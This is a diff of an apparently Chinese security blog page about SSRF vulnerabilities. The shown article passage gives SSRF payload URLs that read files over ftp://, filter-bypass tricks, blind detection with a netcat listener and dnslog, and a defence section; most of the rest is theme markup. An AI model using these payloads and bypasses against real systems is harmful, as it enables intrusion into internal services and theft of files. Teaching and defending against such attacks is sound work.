 <p><strong>1. 匿名访问列出目录</strong></p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">http://localhost/ssrf.php?url=ftp://127.0.0.1:21/<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://localhost/ssrf.php?url=ftp://127.0.0.1:21/</span><br></pre></td></tr></table></figure></div>
 
 <p><strong>2. 读取指定文件</strong></p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">http://localhost/ssrf.php?url=ftp://127.0.0.1:21/flag.txt<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://localhost/ssrf.php?url=ftp://127.0.0.1:21/flag.txt</span><br></pre></td></tr></table></figure></div>
 
 <p><strong>3. 带凭证访问</strong></p>
 <p>格式：<code>ftp://user:password@ip:port/path</code></p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">http://localhost/ssrf.php?url=ftp://admin:123456@10.10.10.5:21/secret.txt<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://localhost/ssrf.php?url=ftp://admin:123456@10.10.10.5:21/secret.txt</span><br></pre></td></tr></table></figure></div>
 
 <h2 id="4-6-云主机元数据读取"><a href="#4-6-云主机元数据读取" class="headerlink" title="4.6 云主机元数据读取"></a>4.6 云主机元数据读取</h2><p>云服务商（如阿里云、AWS、GCP等）通常提供元数据服务（Metadata Service），用于查询当前实例的配置信息。如果存在SSRF漏洞，攻击者可以访问这些接口获取敏感信息（如临时凭证、AccessKey、Token等），进而控制云资源。</p>
 <h3 id="4-6-1-常用元数据地址"><a href="#4-6-1-常用元数据地址" class="headerlink" title="4.6.1 常用元数据地址"></a>4.6.1 常用元数据地址</h3><p><strong>1. AWS (Amazon Web Services) &#x2F; 阿里云 (Alibaba Cloud) &#x2F; 腾讯云</strong></p>
@@ -535,12 +895,12 @@
 </li>
 </ol>
 <h1 id="五、ssrf-常见绕过方式"><a href="#五、ssrf-常见绕过方式" class="headerlink" title="五、ssrf 常见绕过方式"></a>五、ssrf 常见绕过方式</h1><h2 id="5-1-常用绕过方法"><a href="#5-1-常用绕过方法" class="headerlink" title="5.1 常用绕过方法"></a>5.1 常用绕过方法</h2><ol>
-<li><p>@绕过；例如：<a target="_blank" rel="noopener" href="http://abc.com@127.0.0.1/">http://abc.com@127.0.0.1</a></p>
+<li><p>@绕过；例如：<a class="link"   target="_blank" rel="noopener" href="http://abc.com@127.0.0.1/" >http://abc.com@127.0.0.1<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </li>
 <li><p>添加端口号；例如：http:127.0.0.1:8080</p>
 </li>
-<li><p>短地址；例如：<a target="_blank" rel="noopener" href="https://0x9.me/cuGfD">https://0x9.me/cuGfD</a></p>
-<p> 推荐：<a target="_blank" rel="noopener" href="http://tool.chinaz.com/tools/dwz.aspx%E3%80%81https://dwz.cn/">http://tool.chinaz.com/tools/dwz.aspx、https://dwz.cn/</a></p>
+<li><p>短地址；例如：<a class="link"   target="_blank" rel="noopener" href="https://0x9.me/cuGfD" >https://0x9.me/cuGfD<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
+<p> 推荐：<a class="link"   target="_blank" rel="noopener" href="http://tool.chinaz.com/tools/dwz.aspx%E3%80%81https://dwz.cn/" >http://tool.chinaz.com/tools/dwz.aspx、https://dwz.cn/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </li>
 <li><p>可以指向任意ip的域名；例如：xip.io</p>
 </li>
@@ -550,7 +910,7 @@
 </li>
 <li><p>DNS重绑定；</p>
 </li>
-<li><p>利用[::]绕过；例如：http:&#x2F;&#x2F;[::]:80 &#x3D;&#x3D; <a target="_blank" rel="noopener" href="http://127.0.0.1/">http://127.0.0.1:80</a></p>
+<li><p>利用[::]绕过；例如：http:&#x2F;&#x2F;[::]:80 &#x3D;&#x3D; <a class="link"   target="_blank" rel="noopener" href="http://127.0.0.1/" >http://127.0.0.1:80<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </li>
 <li><p>句号绕过；例如：127。0。0。1 &#x3D;&#x3D; 127.0.0.1</p>
 </li>
@@ -558,7 +918,7 @@
 </li>
 </ol>
 <h2 id="5-2-常见限制"><a href="#5-2-常见限制" class="headerlink" title="5.2 常见限制"></a>5.2 常见限制</h2><ol>
-<li>限制为<a target="_blank" rel="noopener" href="http://www.xxx.com/">http://www.xxx.com</a> 域名</li>
+<li>限制为<a class="link"   target="_blank" rel="noopener" href="http://www.xxx.com/" >http://www.xxx.com<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a> 域名</li>
 </ol>
 <p>采用http基本身份认证的方式绕过，即@；</p>
 <p>利用<code>http://www.xxx.com@www.xxc.com == http://www.xxc.com</code>进行绕过</p>
@@ -575,18 +935,18 @@
 <p>（2）采取短地址</p>
 <h1 id="六、SSRF-盲打"><a href="#六、SSRF-盲打" class="headerlink" title="六、SSRF 盲打"></a>六、SSRF 盲打</h1><p>当 SSRF 完全没有回显来获取 SSRF 的利用结果的时候，可以通过外带去判断是否存在 SSRF，可以通过利用 dnslog 或者 vps 主机监听来判断是否存在漏洞；</p>
 <p>如在 vps 主机上进行监听</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">nc -lvvp 20044<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nc -lvvp 20044</span><br></pre></td></tr></table></figure></div>
 
 <p>然后可能存在漏洞的位置写如 vps 监听的 ip 和端口</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">?url=http://127.0.0.1:20044<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?url=http://127.0.0.1:20044</span><br></pre></td></tr></table></figure></div>
 
-<p>也可以通过 dnslog 平台实现<a target="_blank" rel="noopener" href="https://dig.pm/">https://dig.pm/</a>、<a target="_blank" rel="noopener" href="http://dnslog.cn/">http://dnslog.cn/</a></p>
+<p>也可以通过 dnslog 平台实现<a class="link"   target="_blank" rel="noopener" href="https://dig.pm/" >https://dig.pm/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a>、<a class="link"   target="_blank" rel="noopener" href="http://dnslog.cn/" >http://dnslog.cn/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 <h1 id="七、SSRF-防御方案"><a href="#七、SSRF-防御方案" class="headerlink" title="七、SSRF 防御方案"></a>七、SSRF 防御方案</h1><p>ssrf 的防御思路通常有以下几种：</p>
 <ol>
 <li>限制危险协议，仅允许必要的协议，如 http、https；禁止危险协议，如 file:&#x2F;&#x2F;、gopher:&#x2F;&#x2F;、dict:&#x2F;&#x2F;；</li>
 <li>设置 ip 黑名单，禁止访问私钥 ip 端和 保留地址</li>
 </ol>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 127.0.0.0/8, 169.254.0.0/16<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 127.0.0.0/8, 169.254.0.0/16</span><br></pre></td></tr></table></figure></div>
 
 <ol start="3">
 <li>限制请求的端口为 http 常用的端口，如：80、443、8080、8090；</li>
@@ -606,381 +966,402 @@
 </li>
 </ol>
 <h1 id="参考链接"><a href="#参考链接" class="headerlink" title="参考链接"></a>参考链接</h1><ol>
-<li><a target="_blank" rel="noopener" href="https://www.cnblogs.com/miruier/p/13907150.html">https://www.cnblogs.com/miruier/p/13907150.html</a></li>
-<li><a target="_blank" rel="noopener" href="https://www.freebuf.com/articles/web/333318.html">https://www.freebuf.com/articles/web/333318.html</a></li>
-<li><a target="_blank" rel="noopener" href="https://xz.aliyun.com/news/5847">https://xz.aliyun.com/news/5847</a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://www.cnblogs.com/miruier/p/13907150.html" >https://www.cnblogs.com/miruier/p/13907150.html<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://www.freebuf.com/articles/web/333318.html" >https://www.freebuf.com/articles/web/333318.html<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://xz.aliyun.com/news/5847" >https://xz.aliyun.com/news/5847<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
 </ol>
 
-                
-              </div>
-            
-            <hr/>
-            <div>
-              <div class="post-metas my-3">
-  
-    <div class="post-meta mr-3 d-flex align-items-center">
-      <i class="iconfont icon-category"></i>
-      
+		</div>
 
-<span class="category-chains">
-  
-  
-    
-      <span class="category-chain">
+		
+		<div class="post-copyright-info w-full my-8 px-2 sm:px-6 md:px-8">
+			<div class="article-copyright-info-container">
+    <ul>
+        <li><strong>标题:</strong> web漏洞之SSRF</li>
+        <li><strong>作者:</strong> coojoo</li>
+        <li><strong>创建于
+                :</strong> 2025-02-20 15:43:27</li>
         
-  <a href="/categories/web%E5%9F%BA%E7%A1%80%E6%BC%8F%E6%B4%9E/" class="category-chain-item">web基础漏洞</a>
-  
-  
+            <li>
+                <strong>更新于
+                    :</strong> 2026-04-27 14:33:12
+            </li>
+        
+        <li>
+            <strong>链接:</strong> https://coojoo.cn/2025/02/20/web漏洞之SSRF/
+        </li>
+        <li>
+            <strong>
+                版权声明:
+            </strong>
+            
 
-      </span>
-    
-  
-</span>
-
-    </div>
-  
-  
-    <div class="post-meta">
-      <i class="iconfont icon-tags"></i>
-      
-        <a href="/tags/SSRF/" class="print-no-link">#SSRF</a>
-      
-        <a href="/tags/%E5%9F%BA%E7%A1%80%E6%BC%8F%E6%B4%9E/" class="print-no-link">#基础漏洞</a>
-      
-    </div>
-  
+            
+                本文章采用 <a class="license" target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by/4.0">CC BY 4.0</a> 进行许可。
+            
+        </li>
+    </ul>
 </div>
 
+		</div>
+		
 
-              
-  
+		
+		<ul class="post-tags-box text-lg mt-1.5 flex-wrap justify-center flex md:hidden">
+			
+			<li class="tag-item mx-0.5">
+				<a href="/tags/%E5%9F%BA%E7%A1%80%E6%BC%8F%E6%B4%9E/">#基础漏洞</a>&nbsp;
+			</li>
+			
+			<li class="tag-item mx-0.5">
+				<a href="/tags/SSRF/">#SSRF</a>&nbsp;
+			</li>
+			
+		</ul>
+		
 
-  <div class="license-box my-3">
-    <div class="license-title">
-      <div>web漏洞之SSRF</div>
-      <div>https://coojoo.cn/2025/02/20/web漏洞之SSRF/</div>
-    </div>
-    <div class="license-meta">
-      
-        <div class="license-meta-item">
-          <div>作者</div>
-          <div>Candy</div>
-        </div>
-      
-      
-        <div class="license-meta-item license-meta-date">
-          <div>发布于</div>
-          <div>2025年2月20日</div>
-        </div>
-      
-      
-        <div class="license-meta-item license-meta-date">
-          <div>更新于</div>
-          <div>2026年4月27日</div>
-        </div>
-      
-      
-        <div class="license-meta-item">
-          <div>许可协议</div>
-          <div>
+		
+
+		
+		<div class="article-nav my-8 flex justify-between items-center px-2 sm:px-6 md:px-8">
+			
+			<div class="article-prev border-border-color shadow-redefine-flat shadow-shadow-color-2 rounded-medium px-4 py-2 hover:shadow-redefine-flat-hover hover:shadow-shadow-color-2">
+				<a class="prev" rel="prev" href="/2025/02/24/%E5%85%8D%E5%85%A5%E5%9C%9F%EF%BC%88%E4%B8%80%EF%BC%89%E5%9F%BA%E7%A1%80%E7%AF%87/">
+					<span class="left arrow-icon flex justify-center items-center">
+						<i class="fa-solid fa-chevron-left"></i>
+					</span>
+					<span class="title flex justify-center items-center">
+						<span class="post-nav-title-item truncate max-w-48">免入土（一）基础篇</span>
+						<span class="post-nav-item">上一篇</span>
+					</span>
+				</a>
+			</div>
+			
+			
+			<div class="article-next border-border-color shadow-redefine-flat shadow-shadow-color-2 rounded-medium px-4 py-2 hover:shadow-redefine-flat-hover hover:shadow-shadow-color-2">
+				<a class="next" rel="next" href="/2025/02/20/%E8%AE%BA%E5%A6%82%E4%BD%95%E5%BC%80%E5%8F%91%E6%8E%A2%E6%B5%8B%E5%99%A8/">
+					<span class="title flex justify-center items-center">
+						<span class="post-nav-title-item truncate max-w-48">基本扫描器的开发方法</span>
+						<span class="post-nav-item">下一篇</span>
+					</span>
+					<span class="right arrow-icon flex justify-center items-center">
+						<i class="fa-solid fa-chevron-right"></i>
+					</span>
+				</a>
+			</div>
+			
+		</div>
+		
+
+
+		
+	</div>
+
+	
+	<div class="toc-content-container">
+		<div class="post-toc-wrap">
+	<div class="post-toc">
+		<div class="toc-title">目录</div>
+		<div class="page-title">web漏洞之SSRF</div>
+		<ol class="nav"><li class="nav-item nav-level-1"><a class="nav-link" href="#%E4%B8%80%E3%80%81%E5%9F%BA%E7%A1%80%E6%A6%82%E5%BF%B5"><span class="nav-text">一、基础概念</span></a></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E4%BA%8C%E3%80%81%E6%BC%8F%E6%B4%9E%E5%8E%9F%E7%90%86"><span class="nav-text">二、漏洞原理</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#2-1-%E6%BC%8F%E6%B4%9E%E5%8E%9F%E5%9B%A0"><span class="nav-text">2.1 漏洞原因</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2-2-%E6%BC%8F%E6%B4%9E%E6%94%BB%E5%87%BB%E5%9C%BA%E6%99%AF"><span class="nav-text">2.2 漏洞攻击场景</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E4%B8%89%E3%80%81%E6%BC%8F%E6%B4%9E%E4%BA%A7%E7%94%9F"><span class="nav-text">三、漏洞产生</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#3-1-file-get-contents"><span class="nav-text">3.1 file_get_contents()</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#3-2-fsockopen"><span class="nav-text">3.2 fsockopen()</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#3-3-curl-exec"><span class="nav-text">3.3 curl_exec()</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E5%9B%9B%E3%80%81%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8"><span class="nav-text">四、漏洞利用</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#4-1-ssrf-%E7%AB%AF%E5%8F%A3%E6%8E%A2%E6%B5%8B"><span class="nav-text">4.1 ssrf 端口探测</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#4-2-ssrf-%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96"><span class="nav-text">4.2 ssrf 任意文件读取</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#4-3-dict-%E5%8D%8F%E8%AE%AE%E5%88%A9%E7%94%A8"><span class="nav-text">4.3 dict 协议利用</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#4-3-1-dict-%E5%8D%8F%E8%AE%AE%E8%AF%BB%E5%8F%96-redis-%E7%89%88%E6%9C%AC%E4%BF%A1%E6%81%AF"><span class="nav-text">4.3.1 dict 协议读取 redis 版本信息</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-3-2-dict-%E5%8D%8F%E8%AE%AE%E6%93%8D%E4%BD%9Credis-%E9%94%AE%E5%80%BC%E5%AF%B9"><span class="nav-text">4.3.2 dict 协议操作redis 键值对</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-3-3-dict-%E5%8D%8F%E8%AE%AE%E5%88%A9%E7%94%A8-redis-%E5%86%99%E6%96%87%E4%BB%B6"><span class="nav-text">4.3.3 dict 协议利用 redis 写文件</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-3-4-dict-%E9%85%8D%E7%BD%AE%E5%AE%9A%E6%97%B6%E4%BB%BB%E5%8A%A1%E5%8F%8D%E5%BC%B9-shell"><span class="nav-text">4.3.4 dict 配置定时任务反弹 shell</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#4-4-gopher-%E5%8D%8F%E8%AE%AE%E5%88%A9%E7%94%A8"><span class="nav-text">4.4 gopher 协议利用</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#4-4-1-gopher-%E5%8F%91%E9%80%81-GET-%E6%95%B0%E6%8D%AE%E5%8C%85"><span class="nav-text">4.4.1 gopher 发送 GET 数据包</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-4-2-gopher-%E5%8F%91%E9%80%81-POST-%E6%95%B0%E6%8D%AE%E5%8C%85"><span class="nav-text">4.4.2 gopher 发送 POST 数据包</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-4-3-Gopher-Payload-%E7%94%9F%E6%88%90%E8%84%9A%E6%9C%AC"><span class="nav-text">4.4.3 Gopher Payload 生成脚本</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-4-4-gopher-%E5%88%A9%E7%94%A8-redis-%E5%86%99%E6%96%87%E4%BB%B6"><span class="nav-text">4.4.4 gopher 利用 redis 写文件</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-4-5-gopher-%E9%85%8D%E7%BD%AE%E5%AE%9A%E6%97%B6%E4%BB%BB%E5%8A%A1%E5%8F%8D%E5%BC%B9-shell"><span class="nav-text">4.4.5 gopher 配置定时任务反弹 shell</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#4-5-ftp-%E5%8D%8F%E8%AE%AE%E5%88%A9%E7%94%A8"><span class="nav-text">4.5 ftp 协议利用</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#4-5-1-%E5%86%85%E7%BD%91%E7%AB%AF%E5%8F%A3%E6%8E%A2%E6%B5%8B"><span class="nav-text">4.5.1 内网端口探测</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-5-2-%E8%AF%BB%E5%8F%96%E6%96%87%E4%BB%B6%E4%B8%8E%E7%9B%AE%E5%BD%95%E5%88%97%E8%A1%A8"><span class="nav-text">4.5.2 读取文件与目录列表</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#4-6-%E4%BA%91%E4%B8%BB%E6%9C%BA%E5%85%83%E6%95%B0%E6%8D%AE%E8%AF%BB%E5%8F%96"><span class="nav-text">4.6 云主机元数据读取</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#4-6-1-%E5%B8%B8%E7%94%A8%E5%85%83%E6%95%B0%E6%8D%AE%E5%9C%B0%E5%9D%80"><span class="nav-text">4.6.1 常用元数据地址</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-6-2-%E5%88%A9%E7%94%A8%E7%A4%BA%E4%BE%8B"><span class="nav-text">4.6.2 利用示例</span></a></li></ol></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E4%BA%94%E3%80%81ssrf-%E5%B8%B8%E8%A7%81%E7%BB%95%E8%BF%87%E6%96%B9%E5%BC%8F"><span class="nav-text">五、ssrf 常见绕过方式</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#5-1-%E5%B8%B8%E7%94%A8%E7%BB%95%E8%BF%87%E6%96%B9%E6%B3%95"><span class="nav-text">5.1 常用绕过方法</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#5-2-%E5%B8%B8%E8%A7%81%E9%99%90%E5%88%B6"><span class="nav-text">5.2 常见限制</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E5%85%AD%E3%80%81SSRF-%E7%9B%B2%E6%89%93"><span class="nav-text">六、SSRF 盲打</span></a></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E4%B8%83%E3%80%81SSRF-%E9%98%B2%E5%BE%A1%E6%96%B9%E6%A1%88"><span class="nav-text">七、SSRF 防御方案</span></a></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E5%85%AB%E3%80%81%E9%92%88%E5%AF%B9%E7%BB%95%E8%BF%87%E6%96%B9%E5%BC%8F%E7%9A%84%E9%98%B2%E5%BE%A1%E6%96%B9%E6%A1%88"><span class="nav-text">八、针对绕过方式的防御方案</span></a></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E5%8F%82%E8%80%83%E9%93%BE%E6%8E%A5"><span class="nav-text">参考链接</span></a></li></ol>
+
+	</div>
+</div>
+	</div>
+	
+</div>
+
+			</div>
+
+			
+		</div>
+
+		<div class="main-content-footer">
+			<footer class="footer mt-5 py-5 h-auto text-base text-third-text-color relative border-t-2 border-t-border-color">
+    <div class="info-container py-3 text-center">
+        
+        <div class="text-center">
+            &copy;
             
-              
-              
-                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
-                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
-                    <i class="iconfont icon-cc-by"></i>
-                  </span>
-                </a>
-              
+              <span>2024</span>
+              -
             
-          </div>
+            2026&nbsp;&nbsp;<i class="fa-solid fa-heart fa-beat" style="--fa-animation-duration: 0.8s; color: #ef4444"></i>&nbsp;&nbsp;<a href="/">coojoo</a>
+            
+                
+                <p class="post-count space-x-0.5">
+                    <span>
+                        共撰写了 83 篇文章
+                    </span>
+                    
+                        <span>
+                            共 226.4k 字
+                        </span>
+                    
+                </p>
+            
         </div>
-      
-    </div>
-    <div class="license-icon iconfont"></div>
-  </div>
-
-
-
-              
-                <div class="post-prevnext my-3">
-                  <article class="post-prev col-6">
-                    
-                    
-                      <a href="/2025/02/24/%E5%85%8D%E5%85%A5%E5%9C%9F%EF%BC%88%E4%B8%80%EF%BC%89%E5%9F%BA%E7%A1%80%E7%AF%87/" title="免入土（一）基础篇">
-                        <i class="iconfont icon-arrowleft"></i>
-                        <span class="hidden-mobile">免入土（一）基础篇</span>
-                        <span class="visible-mobile">上一篇</span>
-                      </a>
-                    
-                  </article>
-                  <article class="post-next col-6">
-                    
-                    
-                      <a href="/2025/02/20/%E8%AE%BA%E5%A6%82%E4%BD%95%E5%BC%80%E5%8F%91%E6%8E%A2%E6%B5%8B%E5%99%A8/" title="基本扫描器的开发方法">
-                        <span class="hidden-mobile">基本扫描器的开发方法</span>
-                        <span class="visible-mobile">下一篇</span>
-                        <i class="iconfont icon-arrowright"></i>
-                      </a>
-                    
-                  </article>
-                </div>
-              
+        
+            <script data-swup-reload-script src="https://cn.vercount.one/js"></script>
+            <div class="relative text-center lg:absolute lg:right-[20px] lg:top-1/2 lg:-translate-y-1/2 lg:text-right">
+                
+                    <span id="busuanzi_container_site_uv" class="lg:!block">
+                        <span class="text-sm">访问人数</span>
+                        <span id="busuanzi_value_site_uv"></span>
+                    </span>
+                
+                
+                    <span id="busuanzi_container_site_pv" class="lg:!block">
+                        <span class="text-sm">总访问量</span>
+                        <span id="busuanzi_value_site_pv"></span>
+                    </span>
+                
             </div>
-
+        
+        <div class="relative text-center lg:absolute lg:left-[20px] lg:top-1/2 lg:-translate-y-1/2 lg:text-left">
+            <span class="lg:block text-sm">由 <?xml version="1.0" encoding="utf-8"?><!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"><svg class="relative top-[2px] inline-block align-baseline" version="1.1" id="圖層_1" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" x="0px" y="0px" width="1rem" height="1rem" viewBox="0 0 512 512" enable-background="new 0 0 512 512" xml:space="preserve"><path fill="#0E83CD" d="M256.4,25.8l-200,115.5L56,371.5l199.6,114.7l200-115.5l0.4-230.2L256.4,25.8z M349,354.6l-18.4,10.7l-18.6-11V275H200v79.6l-18.4,10.7l-18.6-11v-197l18.5-10.6l18.5,10.8V237h112v-79.6l18.5-10.6l18.5,10.8V354.6z"/></svg><a target="_blank" class="text-base" href="https://hexo.io">Hexo</a> 驱动</span>
+            <span class="text-sm lg:block">主题&nbsp;<a class="text-base" target="_blank" href="https://github.com/EvanNotFound/hexo-theme-redefine">Redefine v2.9.0</a></span>
+        </div>
+        
+        
+            <div>
+                博客已运行 <span class="odometer" id="runtime_days" ></span> 天 <span class="odometer" id="runtime_hours"></span> 小时 <span class="odometer" id="runtime_minutes"></span> 分钟 <span class="odometer" id="runtime_seconds"></span> 秒
+            </div>
+        
+        
+            <script data-swup-reload-script>
+                try {
+                    function odometer_init() {
+                    const elements = document.querySelectorAll('.odometer');
+                    elements.forEach(el => {
+                        new Odometer({
+                            el,
+                            format: '( ddd).dd',
+                            duration: 200
+                        });
+                    });
+                    }
+                    odometer_init();
+                } catch (error) {}
+            </script>
+        
+        
             
-          </article>
-        </div>
-      </div>
-    </div>
+                
+        
+                
+        
+                
 
-    <div class="side-col d-none d-lg-block col-lg-2">
-      
-  <aside class="sidebar" style="margin-left: -1rem">
-    <div id="toc">
-  <p class="toc-header">
-    <i class="iconfont icon-list"></i>
-    <span>目录</span>
-  </p>
-  <div class="toc-body" id="toc-body"></div>
+                    
+                        <script data-swup-reload-script src="/js/mathjax-loader.js"></script>
+                    
+        
+        
+    </div>  
+</footer>
+		</div>
+	</div>
+
+	
+	<div class="post-tools">
+		<div class="post-tools-container">
+	<ul class="article-tools-list">
+		<!-- TOC aside toggle -->
+		
+		<li class="right-bottom-tools page-aside-toggle">
+			<i class="fa-regular fa-outdent"></i>
+		</li>
+		
+
+		<!-- go comment -->
+		
+	</ul>
+</div>
+	</div>
+	
+
+	<div class="right-side-tools-container">
+		<div class="side-tools-container">
+	<ul class="hidden-tools-list">
+		<li class="right-bottom-tools tool-font-adjust-plus flex justify-center items-center">
+			<i class="fa-regular fa-magnifying-glass-plus"></i>
+		</li>
+
+		<li class="right-bottom-tools tool-font-adjust-minus flex justify-center items-center">
+			<i class="fa-regular fa-magnifying-glass-minus"></i>
+		</li>
+
+		<li class="right-bottom-tools tool-dark-light-toggle flex justify-center items-center">
+			<i class="fa-regular fa-moon"></i>
+		</li>
+
+		<!-- rss -->
+		
+
+		
+
+		<li class="right-bottom-tools tool-scroll-to-bottom flex justify-center items-center">
+			<i class="fa-regular fa-arrow-down"></i>
+		</li>
+	</ul>
+
+	<ul class="visible-tools-list">
+		<li class="right-bottom-tools toggle-tools-list flex justify-center items-center">
+			<i class="fa-regular fa-cog fa-spin"></i>
+		</li>
+		
+		<li class="right-bottom-tools tool-scroll-to-top flex justify-center items-center">
+			<i class="arrow-up fas fa-arrow-up"></i>
+			<span class="percent"></span>
+		</li>
+		
+		
+	</ul>
+</div>
+	</div>
+
+	<div class="image-viewer-container" role="dialog" aria-modal="true" aria-label="图片查看器">
+	<button class="image-viewer-close" type="button" aria-label="关闭">
+		<i class="fa-solid fa-xmark"></i>
+	</button>
+	<button class="image-viewer-prev" type="button" aria-label="上一页">
+		<i class="fa-solid fa-chevron-left"></i>
+	</button>
+	<div class="image-viewer-frame">
+		<img src="" alt="">
+	</div>
+	<div class="image-viewer-exif-panel hidden absolute left-1/2 bottom-20 -translate-x-1/2 w-[min(92vw,420px)] max-h-[60vh] overflow-hidden rounded-2xl bg-background-color-transparent-80 p-4 text-left shadow-redefine-flat backdrop-blur-md" role="dialog" aria-label="EXIF" aria-hidden="true">
+		<div class="flex items-center justify-between mb-3">
+			<span class="text-sm font-semibold text-first-text-color">EXIF</span>
+			<button class="image-viewer-exif-close flex h-8 w-8 items-center justify-center rounded-full bg-background-color-transparent-80 text-first-text-color transition hover:bg-background-color-transparent-40" type="button" aria-label="关闭">
+				<i class="fa-solid fa-xmark text-[0.65rem]"></i>
+			</button>
+		</div>
+		<div class="image-viewer-exif-cards grid grid-cols-1 sm:grid-cols-2 gap-3 max-h-[50vh] overflow-y-auto pr-1 scrollbar-hide"></div>
+		<template class="image-viewer-exif-card-template">
+			<div class="rounded-lg bg-background-color-transparent-40 px-3 py-2">
+				<div class="image-viewer-exif-card-header flex items-center gap-2 mb-1">
+					<i class="image-viewer-exif-card-icon fa-solid fa-circle-info text-xs text-third-text-color"></i>
+					<div class="image-viewer-exif-card-title text-xs font-semibold text-first-text-color"></div>
+				</div>
